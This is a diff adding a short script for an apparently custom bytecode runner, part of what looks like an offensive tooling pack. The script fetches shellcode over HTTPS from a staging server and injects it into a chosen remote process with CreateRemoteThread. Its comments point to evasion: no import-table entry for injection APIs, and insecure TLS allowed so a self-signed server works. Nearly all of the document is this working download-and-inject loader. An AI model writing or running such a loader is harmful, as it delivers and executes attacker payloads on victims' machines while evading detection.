@@ -1,0 +1,44 @@
+# inject_https.cube - virtualized loader over TLS: fetch shellcode with the
+# runner's HTTP hostcall (https.get), then inject it into a remote process
+# with CreateRemoteThread (inject.remote_thread).
+#
+# Same virtualized shape as inject_http, but the TLS handshake is done by
+# the runner's HTTP backend (WinHTTP on Windows): no raw-socket TLS in the
+# bytecode, still no import-table entry for any injection API. Lab posture
+# keeps allow_insecure_tls ON, so a self-signed staging server works.
+#
+# usage:
+#   runbc load.inject_https url=https://198.51.100.5:8444/sc.bin pid=1234
+#   (pid: target process, e.g. the pid given by ops.ps)
+#
+# Runner requirement: an HTTP-enabled build (BCVM_ENABLE_WINHTTP).
+#
+# META name: inject_https
+# META desc: HTTPS-fetch shellcode (TLS via the runner) and inject it (CreateRemoteThread) into a remote process
+# META platform: windows
+# META pack: load
+# META arg: url "HTTPS URL of the shellcode" required
+# META arg: pid "target process id" required
+
+#import job
+#import https
+#import inject
+
+job.usage = "usage: runbc load.inject_https url=https://<srv>/sc.bin pid=<target>"
+job.req = "url pid"
+
+def main():
+    if job.ready("windows", "FFI NET") == 0:
+        return 1
+    iv_buf = https.get(argv.get("url"))
+    if iv_buf == 0:
+        print("[inject_https] fetch failed: " + https.err)
+        return 1
+    iv_pid = argv.int("pid")
+    if inject.remote_thread(iv_pid, iv_buf, 0, https.len) == 0:
+        return 1
+    print("[inject_https] HTTP " + str(https.status) + " -> injected " + str(https.len) + " bytes (pid " + str(iv_pid) + "), expect the payload marker")
+    print("___JSON___{\"type\":\"inject\",\"method\":\"remote_thread\",\"tls\":1,\"pid\":" + str(iv_pid) + ",\"raddr\":" + str(inject.raddr) + ",\"bytes\":" + str(https.len) + "}")
+    return 0
+
+main()
